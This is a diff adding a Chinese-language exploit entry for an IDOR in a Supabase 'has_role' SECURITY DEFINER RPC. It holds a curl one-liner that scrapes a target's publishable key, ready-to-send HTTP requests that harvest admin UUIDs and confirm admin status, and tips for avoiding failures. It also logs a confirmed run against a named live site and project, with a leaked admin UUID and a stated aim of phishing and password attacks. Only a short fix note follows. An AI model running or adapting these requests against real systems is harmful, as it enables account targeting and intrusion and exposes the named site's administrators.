@@ -1,0 +1,60 @@
+# Supabase PostgREST SECURITY DEFINER RPC has_role：任意已认证用户查询任意 UUID 角色（身份 IDOR）
+
+## 原理
+Supabase 项目模板（含 Lovable 等 AI 生成后端）常建 `public.has_role(_user_id uuid, _role text) RETURNS boolean`
+的 SECURITY DEFINER 函数：以函数属主身份绕过 RLS 读 user_roles。但函数体未校验
+「调用者 == _user_id 或调用者本身是管理员」，且默认对 authenticated 角色开放 EXECUTE。
+于是任意已认证普通用户可把**任意 UUID** 当参数查询其角色。配合匿名可读表里泄露的管理员 UUID
+（updated_by / created_by / handled_by 等审计外键），即可精确确认管理员账号身份。
+
+## 前置条件
+1. 前端 bundle 硬编码的 publishable key（sb_publishable_…，公开性质非机密）+ Supabase 数据面域名。
+   获取：`curl -s https://<TARGET>/assets/*.js | grep -o 'sb_publishable_[A-Za-z0-9_-]*'`
+   （同库 id=744 条目的三步速判可复用）。
+2. 一个已注册并**邮箱确认**的普通用户 JWT（需要 authenticated 身份；纯匿名 apikey 通常不够）。
+
+## 复现请求
+① 收集管理员 UUID（匿名可读的表，重点看 updated_by/created_by 等审计字段）：
+```http
+GET /rest/v1/referral_settings?select=* HTTP/1.1
+Host: <SUPABASE_PROJECT>.supabase.co
+apikey: <PUBLISHABLE_KEY>
+```
+
+② 用普通用户 JWT 调 RPC 查询该 UUID 的 admin 角色：
+```http
+POST /rest/v1/rpc/has_role HTTP/1.1
+Host: <SUPABASE_PROJECT>.supabase.co
+apikey: <PUBLISHABLE_KEY>
+Authorization: Bearer <REDACTED:普通用户JWT>
+Content-Type: application/json
+
+{"_user_id":"<泄露的管理员UUID>","_role":"admin"}
+```
+
+③ 阴性对照（必做，排除常量返回/HTTP200 伪阳性）：
+- 同 JWT + 随机不存在的 UUID → 期望 `false`
+- 同 JWT + 自己的 UUID → 期望 `false`
+- 换 `_role` 值（如 "moderator"）→ 观察返回是否随角色变化
+
+## 判据
+- ② 返回 200 且 body 为纯 JSON boolean `true`（无引号），且 ③ 随机 UUID 返回 `false`
+  → IDOR 成立且该 UUID 确为 admin。
+- 即使查询对象无角色返回 false，「任意 UUID 可查」本身已是越权原语，可批量枚举身份。
+
+## 常见失败原因
+- 只带 apikey 不带 Bearer JWT → 按匿名身份处理，RPC 401/权限拒绝（has_role 一般只授 authenticated）。
+- JWT 所属用户未邮箱确认 → authenticated 声明不生效，RPC 拒绝。
+- 项目 revoke 了 PUBLIC/AUTHENTICATED 对该函数的 EXECUTE → 404/403，此路不通。
+- 新版 sb_publishable_ key 与 JWT 需同时携带。
+
+## 本靶验证（2026-11-05，task#45 finding_id=252）
+- 目标数据面：dqxpvtvtxpjhqjbvjyhy.supabase.co（card2cash.exchange，Lovable Cloud）；
+  Lovable 网关与 Supabase 直连结果一致。
+- GET /rest/v1/referral_settings?select=* → 200，updated_by="5622a376-df8e-40b8-890b-097dd027e348"。
+- POST /rest/v1/rpc/has_role {该UUID,'admin'} → 200 `true`；随机 UUID → 200 `false`；本人 UUID → 200 `false`。
+- 结论：普通用户可枚举/确认管理员账号身份，为定向钓鱼/口令攻击/凭据猜测提供精确目标。
+
+## 价值与后续
+- 成本极低：拿到泄露 UUID 即可单请求确认高权账号，配合表结构泄露（同库 id=744）可批量做。
+- 修复参考：has_role 函数体内加 `auth.uid() = _user_id` 或调用者 admin 校验，或仅授予 admin 角色 EXECUTE。
